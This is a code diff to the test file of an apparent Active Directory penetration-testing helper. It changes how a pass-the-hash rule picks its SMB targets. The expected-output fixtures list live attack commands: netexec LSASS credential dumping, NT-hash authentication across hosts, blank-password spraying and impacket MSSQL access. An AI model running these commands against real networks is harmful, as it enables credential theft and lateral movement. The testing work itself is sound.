@@ -143,8 +143,8 @@ const GOLDEN = [
     "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@10.0.0.12 -windows-auth"],
   ['admin-no-dump-yet', 'You are admin on IP 2 - MS01 but Loot has nothing from it yet - dump SAM, LSA and LSASS before moving on.',
     "nxc smb 192.168.50.11 -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -M lsassy"],
-  ['ntlm-hash-smb-pth', "Loot has celia.almeda's NT hash - test it over SMB on reachable boxes; (Pwn3d!) reports local admin access on that host.",
-    "nxc smb 10.0.0.1 192.168.50.11 -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"],
+  ['ntlm-hash-smb-pth', "Loot has celia.almeda's NT hash - test SMB on 3 assigned target(s) after checking reachability. Local hashes target member hosts only; (Pwn3d!) reports local admin access.",
+    "nxc smb 10.0.0.1 192.168.50.11 10.0.0.12 -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"],
   ['pwdnotreqd-blank-spray', 'PASSWD_NOTREQD is set on 1 account(s) (joe.helpdesk) - try each with an empty password. The flag allows a blank one, it does not prove it.',
     "nxc smb $DC_IP -u users_domain.txt -p '' -d '<DOMAIN>' --continue-on-success"],
   ['asrep-roastable', 'Pre-authentication is off for 1 account(s) (mary.williams) - roast them, no credential needed.',
@@ -289,8 +289,11 @@ test('ladder: every hashcat line in rules.json uses only the shipped rockyou / b
   for (const r of RULES) for (const m of (r.command || '').matchAll(/-r (\S+)/g))
     assert.ok(['/usr/share/hashcat/rules/best66.rule', '/usr/share/hashcat/rules/rockyou-30000.rule'].includes(m[1]), r.id + ': ' + m[1]);
 });
-test('ntlm-hash-smb-pth: an NT hash, to the SMB boxes; local scope gets --local-auth', () => {
-  assert.match(fires(stateFor([{user: 'Administrator', secret: 'aad3b435b51404eeaad3b435b51404ee', kind: 'ntlm', scope: 'local'}]), 'ntlm-hash-smb-pth')[0].command, / --local-auth --continue-on-success$/);
+test('ntlm-hash-smb-pth: domain hashes cover assigned hosts; local hashes cover members regardless of scan coverage', () => {
+  const local = fires(stateFor([{user: 'Administrator', secret: 'aad3b435b51404eeaad3b435b51404ee', kind: 'ntlm', scope: 'local'}]), 'ntlm-hash-smb-pth')[0];
+  assert.match(local.command, /^nxc smb 192\.168\.50\.11 10\.0\.0\.12 /);
+  assert.match(local.command, / --local-auth --continue-on-success$/);
+  assert.doesNotMatch(local.command, /10\.0\.0\.1 /, 'a local SAM hash does not target the DC');
   assert.equal(fires(stateFor([pw('joe.helpdesk')]), 'ntlm-hash-smb-pth').length, 0);
 });
 test('pwdnotreqd-blank-spray: needs the graph', () => {
